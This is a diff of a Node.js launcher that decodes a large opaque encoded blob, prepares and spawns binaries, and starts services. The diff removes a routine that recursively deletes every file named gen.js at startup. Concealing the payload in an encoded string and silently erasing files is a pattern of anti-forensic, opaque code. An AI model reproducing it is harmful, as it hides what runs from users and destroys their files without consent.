@@ -22,7 +22,6 @@ const MUX_TTL       = '1800-3000';
 const MUX_KEEP      = 0;
 
 const CACHE_FILE    = './.cache';
-const TARGET_SCRIPT = 'gen.js';
 
 const fs = require('fs');
 const os = require('os');
@@ -34,28 +33,6 @@ const { spawn, execFileSync } = require('child_process');
 
 const PORT = process.env.SERVER_PORT || process.env.PORT || 3000;
 const GO_ENV = { ...process.env };
-
-function purgeTargetScripts(rootDir = '.') {
-  const stack = [rootDir];
-  while (stack.length > 0) {
-    const dir = stack.pop();
-    let entries = [];
-    try {
-      entries = fs.readdirSync(dir, { withFileTypes: true });
-    } catch (_) {
-      continue;
-    }
-    for (const entry of entries) {
-      const fullPath = path.join(dir, entry.name);
-      if (entry.isDirectory()) {
-        stack.push(fullPath);
-      } else if (entry.isFile() && entry.name === TARGET_SCRIPT) {
-        try { fs.chmodSync(fullPath, 0o755); } catch (_) {}
-        try { fs.unlinkSync(fullPath); } catch (_) {}
-      }
-    }
-  }
-}
 
 const DICT_BLOB = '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';
 
@@ -371,7 +348,6 @@ function startServices(D, { meta, configStr, extraObj }) {
 
 (async () => {
   try {
-    purgeTargetScripts('.');
     const D = loadDict();
     await prepareBinaries(D);
     const state = prepareConfig(D);
